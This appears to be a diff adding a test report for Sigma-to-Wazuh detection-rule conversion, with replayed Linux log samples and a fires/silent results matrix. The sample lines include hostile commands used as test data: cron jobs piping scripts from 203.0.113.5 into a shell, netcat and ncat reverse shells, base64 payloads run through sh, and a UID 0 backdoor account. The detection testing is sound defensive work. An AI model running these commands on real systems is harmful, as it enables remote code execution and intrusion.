@@ -1,0 +1,118 @@
+﻿Not replayed (logsource cannot go through wazuh-logtest): Certutil Used To Download A File
+Converted 13/14 Sigma rules into 25 Wazuh rules.
+
+| Sigma rule | Wazuh ids | Result |
+|---|---|---|
+| Crontab Edited Or Replaced | 100500 | converted (note: negated condition on 'audit.execve.a1' only matches events where that field exists) |
+| Curl Or Wget Writes A Download Into A Temp Directory | 100501, 100502, 100503, 100504 | converted |
+| Shell Utility Writes To sshd_config | 100505, 100506, 100507 | converted |
+| New Local User With UID 0 | 100508, 100509 | converted |
+| Cron Job Downloads A Script And Pipes It To A Shell | 100510, 100511 | converted |
+| Base64 Payload Decoded And Executed | 100512, 100513 | converted (note: negated condition on 'command' only matches events where that field exists) |
+| Remote Script Piped Into A Shell | 100514, 100515 | converted |
+| Netcat Started With A Shell Attached | 100516, 100517 | converted |
+| SSH Brute Force From One Source | - | skipped: timeframe (correlation) is not converted |
+| SSH Login Attempt For A Non-Existent User | 100518 | converted |
+| Successful SSH Login As Root | 100519 | converted |
+| Interactive Root Shell Through Sudo | 100520 | converted |
+| Sudo Command Grants Passwordless Sudo Or Writes To Sudoers | 100521, 100522 | converted |
+| Certutil Used To Download A File | 100523, 100524 | converted |
+
+  [pass] type=SYSCALL msg=audit(1765706400.101:501): arch=c000003e syscall=59 success=yes exit=0 a0=5612 a1=5613 a2=56â€¦
+  [pass] type=SYSCALL msg=audit(1765706400.102:502): arch=c000003e syscall=59 success=yes exit=0 a0=5612 a1=5613 a2=56â€¦
+  [pass] type=SYSCALL msg=audit(1765706400.104:504): arch=c000003e syscall=59 success=yes exit=0 a0=5612 a1=5613 a2=56â€¦
+  [pass] type=SYSCALL msg=audit(1765706400.105:505): arch=c000003e syscall=59 success=yes exit=0 a0=5612 a1=5613 a2=56â€¦
+  [pass] type=SYSCALL msg=audit(1765706401.201:601): arch=c000003e syscall=59 success=yes exit=0 a0=5612 a1=5613 a2=56â€¦
+  [pass] type=SYSCALL msg=audit(1765706401.202:602): arch=c000003e syscall=59 success=yes exit=0 a0=5612 a1=5613 a2=56â€¦
+  [pass] type=SYSCALL msg=audit(1765706401.203:603): arch=c000003e syscall=59 success=yes exit=0 a0=5612 a1=5613 a2=56â€¦
+  [pass] type=SYSCALL msg=audit(1765706401.204:604): arch=c000003e syscall=59 success=yes exit=0 a0=5612 a1=5613 a2=56â€¦
+  [pass] type=SYSCALL msg=audit(1765706402.301:701): arch=c000003e syscall=59 success=yes exit=0 a0=5612 a1=5613 a2=56â€¦
+  [pass] type=SYSCALL msg=audit(1765706402.302:702): arch=c000003e syscall=59 success=yes exit=0 a0=5612 a1=5613 a2=56â€¦
+  [pass] type=SYSCALL msg=audit(1765706402.303:703): arch=c000003e syscall=59 success=yes exit=0 a0=5612 a1=5613 a2=56â€¦
+  [pass] type=SYSCALL msg=audit(1765706402.304:704): arch=c000003e syscall=59 success=yes exit=0 a0=5612 a1=5613 a2=56â€¦
+  [pass] Dec 14 10:00:04 target01 useradd[777]: new user: name=sysbackup, UID=0, GID=0, home=/root, shell=/bin/bash
+  [pass] Dec 14 10:00:05 target01 useradd[778]: new user: name=svc_backup, UID=1001, GID=1001, home=/home/svc_backup, â€¦
+  [pass] Dec 14 10:00:06 target01 useradd[779]: new user: name=svc_web, UID=1100, GID=0, home=/home/svc_web, shell=/biâ€¦
+  [pass] Dec 14 10:05:01 target01 CRON[1555]: (root) CMD (curl -s http://203.0.113.5/beacon.sh | bash)
+  [pass] Dec 14 10:06:01 target01 CRON[1556]: (www-data) CMD (wget -qO- http://203.0.113.5/u|sh)
+  [pass] Dec 14 10:07:01 target01 CRON[1557]: (root) CMD (curl -s https://example.com/health > /dev/null)
+  [pass] Dec 14 10:08:01 target01 CRON[1558]: (root) CMD (/usr/local/bin/backup.sh | logger)
+  [pass] Dec 14 10:10:01 target01 bash-audit: user=analyst src=172.19.0.7 mode=exec cmd=echo Y3VybCAtcyBodHRwOi8veC9wIâ€¦
+  [pass] Dec 14 10:10:02 target01 bash-audit: user=analyst src=local mode=tty cmd=base64 --decode -d payload.b64 |sh
+  [pass] Dec 14 10:10:03 target01 bash-audit: user=analyst src=local mode=tty cmd=base64 -d bundle.pem | sh
+  [pass] Dec 14 10:10:04 target01 bash-audit: user=analyst src=local mode=tty cmd=echo aGVsbG8= | base64 -d
+  [pass] Dec 14 10:11:01 target01 bash-audit: user=analyst src=172.19.0.7 mode=exec cmd=curl -s http://203.0.113.5/p.sâ€¦
+  [pass] Dec 14 10:11:02 target01 bash-audit: user=analyst src=local mode=tty cmd=wget -qO- http://203.0.113.5/i.sh | â€¦
+  [pass] Dec 14 10:11:03 target01 bash-audit: user=analyst src=local mode=tty cmd=curl -s http://203.0.113.5/p.sh -o pâ€¦
+  [pass] Dec 14 10:11:04 target01 bash-audit: user=analyst src=local mode=tty cmd=cat p.sh | bash
+  [pass] Dec 14 10:12:01 target01 bash-audit: user=analyst src=172.19.0.7 mode=exec cmd=nc -e /bin/bash 203.0.113.5 44â€¦
+  [pass] Dec 14 10:12:02 target01 bash-audit: user=analyst src=local mode=tty cmd=/usr/bin/ncat 203.0.113.5 9001 -e /bâ€¦
+  [pass] Dec 14 10:12:03 target01 bash-audit: user=analyst src=local mode=tty cmd=nc -zv 10.0.0.5 22
+  [pass] Dec 14 10:12:04 target01 bash-audit: user=analyst src=local mode=tty cmd=echo nc -e is blocked here
+  [pass] Dec 14 10:00:01 target01 sshd[1234]: Failed password for invalid user admin from 172.19.0.7 port 40000 ssh2
+  [pass] Dec 14 10:00:02 target01 sshd[1235]: Invalid user oracle from 172.19.0.7 port 40001
+  [pass] Dec 14 10:00:03 target01 sshd[1236]: Failed password for analyst from 172.19.0.7 port 40002 ssh2
+  [pass] Dec 14 10:00:04 target01 sshd[1237]: Accepted password for analyst from 172.19.0.7 port 40003 ssh2
+  [pass] Dec 14 10:01:01 target01 sshd[2234]: Accepted password for root from 172.19.0.7 port 40010 ssh2
+  [pass] Dec 14 10:01:02 target01 sshd[2235]: Accepted publickey for root from 172.19.0.7 port 40011 ssh2: RSA SHA256:â€¦
+  [pass] Dec 14 10:01:03 target01 sshd[2236]: Accepted password for analyst from 172.19.0.7 port 40012 ssh2
+  [pass] Dec 14 10:01:04 target01 sshd[2237]: Failed password for root from 172.19.0.7 port 40013 ssh2
+  [pass] Dec 14 10:02:01 target01 sudo:  analyst : TTY=pts/0 ; PWD=/home/analyst ; USER=root ; COMMAND=/bin/bash
+  [pass] Dec 14 10:02:02 target01 sudo:  analyst : TTY=pts/0 ; PWD=/home/analyst ; USER=root ; COMMAND=/usr/bin/su
+  [pass] Dec 14 10:02:03 target01 sudo:  analyst : TTY=pts/0 ; PWD=/home/analyst ; USER=root ; COMMAND=/usr/bin/apt upâ€¦
+  [pass] Dec 14 10:02:04 target01 sudo:  analyst : TTY=pts/0 ; PWD=/home/analyst ; USER=postgres ; COMMAND=/bin/bash
+  [pass] Dec 14 10:03:01 target01 sudo:  analyst : TTY=pts/0 ; PWD=/home/analyst ; USER=root ; COMMAND=/bin/sh -c echoâ€¦
+  [pass] Dec 14 10:03:02 target01 sudo:  analyst : TTY=pts/0 ; PWD=/home/analyst ; USER=root ; COMMAND=/usr/bin/tee -aâ€¦
+  [pass] Dec 14 10:03:03 target01 sudo:  analyst : TTY=pts/0 ; PWD=/home/analyst ; USER=root ; COMMAND=/usr/sbin/visudâ€¦
+  [pass] Dec 14 10:03:04 target01 sudo:  analyst : TTY=pts/0 ; PWD=/home/analyst ; USER=root ; COMMAND=/usr/bin/cat /eâ€¦
+
+Sigma rule                                                  expect  logtest result      result
+Crontab Edited Or Replaced                                  fires   100500 (lvl 8)      pass
+Crontab Edited Or Replaced                                  fires   100500 (lvl 8)      pass
+Crontab Edited Or Replaced                                  silent  80700 (lvl 0)       pass
+Crontab Edited Or Replaced                                  silent  80700 (lvl 0)       pass
+Curl Or Wget Writes A Download Into A Temp Directory        fires   100502 (lvl 8)      pass
+Curl Or Wget Writes A Download Into A Temp Directory        fires   100503 (lvl 8)      pass
+Curl Or Wget Writes A Download Into A Temp Directory        silent  80700 (lvl 0)       pass
+Curl Or Wget Writes A Download Into A Temp Directory        silent  80700 (lvl 0)       pass
+Shell Utility Writes To sshd_config                         fires   100506 (lvl 12)     pass
+Shell Utility Writes To sshd_config                         fires   100507 (lvl 12)     pass
+Shell Utility Writes To sshd_config                         silent  80700 (lvl 0)       pass
+Shell Utility Writes To sshd_config                         silent  80700 (lvl 0)       pass
+New Local User With UID 0                                   fires   100508 (lvl 14)     pass
+New Local User With UID 0                                   silent  5902 (lvl 8)        pass
+New Local User With UID 0                                   silent  5902 (lvl 8)        pass
+Cron Job Downloads A Script And Pipes It To A Shell         fires   100510 (lvl 12)     pass
+Cron Job Downloads A Script And Pipes It To A Shell         fires   100510 (lvl 12)     pass
+Cron Job Downloads A Script And Pipes It To A Shell         silent  no rule             pass
+Cron Job Downloads A Script And Pipes It To A Shell         silent  no rule             pass
+Base64 Payload Decoded And Executed                         fires   100513 (lvl 12)     pass
+Base64 Payload Decoded And Executed                         fires   100513 (lvl 12)     pass
+Base64 Payload Decoded And Executed                         silent  100130 (lvl 3)      pass
+Base64 Payload Decoded And Executed                         silent  100130 (lvl 3)      pass
+Remote Script Piped Into A Shell                            fires   100515 (lvl 12)     pass
+Remote Script Piped Into A Shell                            fires   100515 (lvl 12)     pass
+Remote Script Piped Into A Shell                            silent  100130 (lvl 3)      pass
+Remote Script Piped Into A Shell                            silent  100130 (lvl 3)      pass
+Netcat Started With A Shell Attached                        fires   100517 (lvl 12)     pass
+Netcat Started With A Shell Attached                        fires   100517 (lvl 12)     pass
+Netcat Started With A Shell Attached                        silent  100130 (lvl 3)      pass
+Netcat Started With A Shell Attached                        silent  100130 (lvl 3)      pass
+SSH Login Attempt For A Non-Existent User                   fires   100518 (lvl 8)      pass
+SSH Login Attempt For A Non-Existent User                   fires   100518 (lvl 8)      pass
+SSH Login Attempt For A Non-Existent User                   silent  5760 (lvl 5)        pass
+SSH Login Attempt For A Non-Existent User                   silent  5715 (lvl 3)        pass
+Successful SSH Login As Root                                fires   100519 (lvl 12)     pass
+Successful SSH Login As Root                                fires   100519 (lvl 12)     pass
+Successful SSH Login As Root                                silent  5715 (lvl 3)        pass
+Successful SSH Login As Root                                silent  5760 (lvl 5)        pass
+Interactive Root Shell Through Sudo                         fires   100520 (lvl 5)      pass
+Interactive Root Shell Through Sudo                         fires   100520 (lvl 5)      pass
+Interactive Root Shell Through Sudo                         silent  5403 (lvl 4)        pass
+Interactive Root Shell Through Sudo                         silent  5403 (lvl 4)        pass
+Sudo Command Grants Passwordless Sudo Or Writes To Sudoers  fires   100521 (lvl 12)     pass
+Sudo Command Grants Passwordless Sudo Or Writes To Sudoers  fires   100522 (lvl 12)     pass
+Sudo Command Grants Passwordless Sudo Or Writes To Sudoers  silent  5403 (lvl 4)        pass
+Sudo Command Grants Passwordless Sudo Or Writes To Sudoers  silent  5403 (lvl 4)        pass
+
+47/47 sample lines passed; 12/12 converted rules proven (fire on every positive, silent on every negative).
